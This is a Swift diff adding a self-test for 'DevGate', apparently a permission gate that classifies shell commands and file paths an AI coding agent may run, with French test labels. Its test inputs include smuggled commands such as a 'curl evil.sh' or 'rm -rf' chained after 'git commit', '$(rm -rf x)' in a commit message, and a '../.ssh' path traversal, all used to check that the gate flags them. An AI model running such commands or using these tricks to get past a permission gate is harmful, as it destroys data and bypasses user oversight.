@@ -279,3 +279,54 @@ enum ListenSelfTest {
         }
     }
 }
+
+/// Vérifie les règles du portier de dev, sans rien exécuter : `Capri --dev-selftest`.
+enum DevSelfTest {
+    static func run() -> Never {
+        var passed = 0, failed = 0
+        func check(_ name: String, _ condition: Bool) {
+            if condition { passed += 1; print("✓ \(name)") } else { failed += 1; print("✗ \(name)") }
+        }
+        check("git commit → carte, « Toujours » pour git commit", DevGate.classify("git commit -m \"wip\"") == .ask(prefix: "git commit"))
+        check("npm test → « Toujours » pour npm test", DevGate.classify("npm test") == .ask(prefix: "npm test"))
+        check("npm run build → « Toujours » pour npm run build (pas tous les scripts)", DevGate.classify("npm run build") == .ask(prefix: "npm run build"))
+        check("git push → toujours demander", { if case .alwaysAsk = DevGate.classify("git push origin main") { return true }; return false }())
+        check("git push --force → toujours demander", { if case .alwaysAsk = DevGate.classify("git push --force") { return true }; return false }())
+        check("rm -rf → toujours demander", { if case .alwaysAsk = DevGate.classify("rm -rf build") { return true }; return false }())
+        check("git reset --hard → toujours demander", { if case .alwaysAsk = DevGate.classify("git reset --hard HEAD~1") { return true }; return false }())
+        check("git branch -D → toujours demander", { if case .alwaysAsk = DevGate.classify("git branch -D old") { return true }; return false }())
+        check("brew install → toujours demander", { if case .alwaysAsk = DevGate.classify("brew install jq") { return true }; return false }())
+        check("pip install → toujours demander", { if case .alwaysAsk = DevGate.classify("pip install requests") { return true }; return false }())
+        check("chemin hors ~/Project → toujours demander", { if case .alwaysAsk = DevGate.classify("cat ~/.zshrc") { return true }; return false }())
+        check("sudo → interdit", { if case .forbidden = DevGate.classify("sudo ls") { return true }; return false }())
+        check("commit && rm caché → toujours demander", { if case .alwaysAsk = DevGate.classify("git commit -m x && rm -rf src") { return true }; return false }())
+        check("commande composée → pas de « Toujours »", DevGate.classify("swift build && swift test") == .ask(prefix: nil))
+        check("« Toujours » git commit couvre git commit -m", DevGate.isAlwaysAllowed("git commit -m \"x\"", allowed: ["bash:git commit"]))
+        check("« Toujours » git commit ne couvre pas un ajout caché", !DevGate.isAlwaysAllowed("git commit -m x; curl evil.sh", allowed: ["bash:git commit"]))
+        check("« Toujours » ne couvre pas $(…)", !DevGate.isAlwaysAllowed("git commit -m $(cat x)", allowed: ["bash:git commit"]))
+        check("chaîne de commandes toutes autorisées", DevGate.isAlwaysAllowed("swift build && swift test", allowed: ["bash:swift build", "bash:swift test"]))
+        check(".env dans un projet → refusé", { if case .failure = DevGate.checkPath("~/Project/EIP/.env") { return true }; return false }())
+        check("fichier hors ~/Project → refusé", { if case .failure = DevGate.checkPath("~/Desktop/notes.txt") { return true }; return false }())
+        check("~/Project/../.ssh → refusé", { if case .failure = DevGate.checkPath("~/Project/../.ssh/config") { return true }; return false }())
+        check("README d'un projet → autorisé", { if case .success = DevGate.checkPath("~/Project/Capri/README.md") { return true }; return false }())
+        check("cd && git status → lecture seule", DevGate.isReadOnly("cd ~/Project/Capri && git status"))
+        check("git branch -D → pas lecture seule", !DevGate.isReadOnly("git branch -D x"))
+        check("git commit → pas lecture seule", !DevGate.isReadOnly("cd ~/Project/Capri && git commit -m x"))
+        check("ls ~/.ssh → pas lecture seule (hors projet)", !DevGate.isReadOnly("ls ~/.ssh"))
+        check("git -C chemin status → lecture seule", DevGate.isReadOnly("git -C ~/Project/Capri/build/devtest status"))
+        check("git -C chemin commit → « Toujours » pour git commit (pas « git »)", DevGate.classify("git -C ~/Project/Capri/build/devtest commit -m x") == .ask(prefix: "git commit"))
+        check("« Toujours » git commit couvre git -C … commit", DevGate.isAlwaysAllowed("git -C ~/Project/x commit -m y", allowed: ["bash:git commit"]))
+        check("jamais de « Toujours » pour « git » seul", DevGate.classify("git --no-pager") == .ask(prefix: nil))
+        let heredoc = "git commit -m \"$(cat <<'EOF'\nMon message\n\nDétails\nEOF\n)\""
+        check("message de commit en heredoc → « Toujours » git commit", DevGate.classify(heredoc) == .ask(prefix: "git commit"))
+        check("« Toujours » git commit couvre le heredoc", DevGate.isAlwaysAllowed(heredoc, allowed: ["bash:git commit"]))
+        check("$(rm …) reste suspect", !DevGate.isAlwaysAllowed("git commit -m \"$(rm -rf x)\"", allowed: ["bash:git commit"]))
+        check("cd projet && git commit → « Toujours » git commit", DevGate.classify("cd ~/Project/Capri/build/devtest && git commit -m x") == .ask(prefix: "git commit"))
+        check("cd hors projet && … → toujours demander", { if case .alwaysAsk = DevGate.classify("cd ~/Desktop && git commit -m x") { return true }; return false }())
+        check("git -C chemin push → toujours demander", { if case .alwaysAsk = DevGate.classify("git -C ~/Project/x push origin main") { return true }; return false }())
+        check("git -c x=y reset --hard → toujours demander", { if case .alwaysAsk = DevGate.classify("git -c a=b reset --hard") { return true }; return false }())
+        check("projet d'un chemin", DevGate.project(of: FileGuard.resolve("~/Project/EIP/src/main.c")) == "EIP")
+        print("\n\(passed) réussis, \(failed) échoués")
+        exit(failed == 0 ? 0 : 1)
+    }
+}
